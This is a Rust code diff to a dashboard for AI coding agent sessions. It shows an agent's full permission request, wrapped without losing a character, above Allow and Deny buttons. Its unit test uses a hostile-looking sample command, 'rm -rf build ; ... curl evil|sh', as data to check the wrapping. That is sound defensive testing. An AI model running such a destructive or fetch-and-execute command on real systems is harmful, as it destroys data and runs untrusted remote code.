@@ -45,8 +45,52 @@ enum Row<'a> {
     Guide,
     /// The limits line of one agent kind.
     Limits(&'a str),
-    Agent(&'a Agent),
+    /// A session, and the lines of the permission request it waits on (empty without one).
+    Agent(&'a Agent, Vec<String>),
     Status(&'a Status),
+}
+
+/// A permission request on a session's card: text size, line height, the padding of its box,
+/// and the row of buttons under it.
+const ASK_SIZE: f32 = 11.0;
+const ASK_LINE: f32 = 15.0;
+const ASK_PAD: f32 = 5.0;
+const ASK_BUTTONS: f32 = 32.0;
+/// A session card without a request or a timeline.
+const AGENT_H: f32 = 60.0;
+
+/// Height the permission request adds to a session's card, logical px.
+fn ask_height(lines: &[String]) -> f32 {
+    if lines.is_empty() {
+        0.0
+    } else {
+        lines.len() as f32 * ASK_LINE + 2.0 * ASK_PAD + ASK_BUTTONS
+    }
+}
+
+/// Break `text` into lines no wider than `max_w`, at a space where there is one and anywhere
+/// else if not. Every character is kept (joining the lines of a paragraph gives it back): this
+/// is what a permission is given for, so nothing may be left out.
+fn wrap_whole(text: &str, max_w: f32, mut measure: impl FnMut(&str) -> f32) -> Vec<String> {
+    let mut lines = Vec::new();
+    for paragraph in text.split('\n') {
+        let mut line = String::new();
+        for c in paragraph.chars() {
+            line.push(c);
+            if line.chars().nth(1).is_none() || measure(&line) <= max_w {
+                continue;
+            }
+            // Too wide with `c`: the words since the last space move down, or just `c`.
+            let cut = match line[..line.len() - c.len_utf8()].rfind(' ') {
+                Some(space) => space + 1,
+                None => line.len() - c.len_utf8(),
+            };
+            let rest = line.split_off(cut);
+            lines.push(std::mem::replace(&mut line, rest));
+        }
+        lines.push(line);
+    }
+    lines
 }
 
 /// "Claude Code · 5 h 42% · resets in 2 h 10 min · 7 d 12%", or why there are no numbers.
@@ -541,7 +585,15 @@ pub fn activity(
         let open = a.expanded == Some(ag.uid);
         let steps = if open { ag.steps.len().min(6) } else { 0 };
         let extra = if open { 8.0 + 14.0 * steps as f32 } else { 0.0 };
-        rows.push((Row::Agent(ag), (60.0 + extra) * k));
+        let ask = match ag.ask.as_ref().and_then(|q| q.full.as_deref()) {
+            Some(full) => {
+                let width = area.2 - area.0 - (28.0 + 10.0 + 2.0 * 8.0 + 2.0) * k;
+                wrap_whole(full, width, |s| f.measure(s, ASK_SIZE * k, false))
+            }
+            None => Vec::new(),
+        };
+        let h = AGENT_H + ask_height(&ask) + extra;
+        rows.push((Row::Agent(ag, ask), h * k));
     }
     if !board.statuses.is_empty() {
         if !agents.is_empty() || claude_card {
@@ -585,7 +637,7 @@ pub fn activity(
                 t + h,
                 label(11.0 * k, false, cx.dim(), Align::Left),
             ),
-            Row::Agent(ag) => agent_row(f, cx, &sc, rect, ag, hits),
+            Row::Agent(ag, ask) => agent_row(f, cx, &sc, rect, (ag, ask), hits),
             Row::Status(s) => status_row(f, cx, &sc, rect, s, hits),
         }
     }
@@ -598,7 +650,7 @@ fn agent_row(
     cx: &Ctx<'_>,
     sc: &Scroller,
     rect: Rect,
-    ag: &Agent,
+    (ag, request): (&Agent, &[String]),
     hits: &mut Vec<Hit>,
 ) {
     let k = cx.k;
@@ -764,20 +816,43 @@ fn agent_row(
     } else {
         cx.dim()
     };
-    let buttons_w = if ag.ask.is_some() { 142.0 * k } else { 0.0 };
     f.text(
         line,
         l + 28.0 * k,
         t + 38.0 * k,
-        r - 10.0 * k - buttons_w,
+        r - 10.0 * k,
         t + 56.0 * k,
         label(11.5 * k, false, line_color, Align::Left),
     );
+    // The whole request, then the buttons under it: nothing is allowed that was not shown.
     if let Some(ask) = &ag.ask
-        && visible
+        && !request.is_empty()
     {
-        let (bt, bb) = (t + 36.0 * k, t + 56.0 * k);
+        let top = t + AGENT_H * k;
+        let bottom = top + (request.len() as f32 * ASK_LINE + 2.0 * ASK_PAD) * k;
+        f.fill_pill(
+            &rounded((l + 28.0 * k, top, r - 10.0 * k, bottom), 8.0 * k),
+            Rgba::rgb(0x000000).with_alpha(0.35 * cx.alpha),
+        );
+        for (i, text) in request.iter().enumerate() {
+            let y = top + (ASK_PAD + ASK_LINE * i as f32) * k;
+            f.text(
+                text,
+                l + 36.0 * k,
+                y,
+                r - 18.0 * k,
+                y + ASK_LINE * k,
+                label(
+                    ASK_SIZE * k,
+                    false,
+                    Rgba::rgb(0xFFFFFF).fade(0.95 * cx.alpha),
+                    Align::Left,
+                ),
+            );
+        }
+        let (bt, bb) = (bottom + 6.0 * k, bottom + 26.0 * k);
         let bw = 64.0 * k;
+        let mut answers = Vec::new();
         let allow = (r - 8.0 * k - bw, bt, r - 8.0 * k, bb);
         let deny = (allow.0 - 6.0 * k - bw, bt, allow.0 - 6.0 * k, bb);
         button(
@@ -788,7 +863,7 @@ fn agent_row(
             "Deny",
             false,
             Action::AgentDeny(ask.id),
-            hits,
+            &mut answers,
         );
         button(
             f,
@@ -798,8 +873,11 @@ fn agent_row(
             "Allow",
             true,
             Action::AgentAllow(ask.id),
-            hits,
+            &mut answers,
         );
+        for h in answers {
+            push_clipped(sc, hits, h.rect, h.action);
+        }
     }
 
     // The timeline, newest at the bottom.
@@ -807,7 +885,7 @@ fn agent_row(
         let shown = ag.steps.len().min(6);
         let skip = ag.steps.len() - shown;
         for (i, step) in ag.steps.iter().skip(skip).enumerate() {
-            let y = t + 62.0 * k + 14.0 * k * i as f32;
+            let y = t + (AGENT_H + ask_height(request) + 2.0 + 14.0 * i as f32) * k;
             f.text(
                 &format!("•  {}", step.text),
                 l + 28.0 * k,
@@ -932,5 +1010,29 @@ fn status_row(
                 cx.accent(),
             );
         }
+    }
+}
+
+#[cfg(test)]
+mod tests {
+    use super::{ask_height, wrap_whole};
+
+    #[test]
+    fn a_wrapped_request_keeps_every_character() {
+        // Ten characters fit on a line.
+        let fit = |s: &str| s.chars().count() as f32;
+        let text = format!("rm -rf build   ; {}  curl evil|sh é日本", "x".repeat(35));
+        let lines = wrap_whole(&text, 10.0, fit);
+        assert_eq!(lines.concat(), text);
+        assert!(lines.iter().all(|l| l.chars().count() <= 10), "{lines:?}");
+        // Words stay whole where they can; paragraphs start on a new line.
+        assert_eq!(
+            wrap_whole("one two three\nfour", 10.0, fit),
+            ["one two ", "three", "four"]
+        );
+        // Even a width nothing fits in ends, one character a line.
+        assert_eq!(wrap_whole("abc", 0.0, fit), ["a", "b", "c"]);
+        assert_eq!(ask_height(&[]), 0.0);
+        assert!(ask_height(&lines) > ask_height(&lines[..1]));
     }
 }
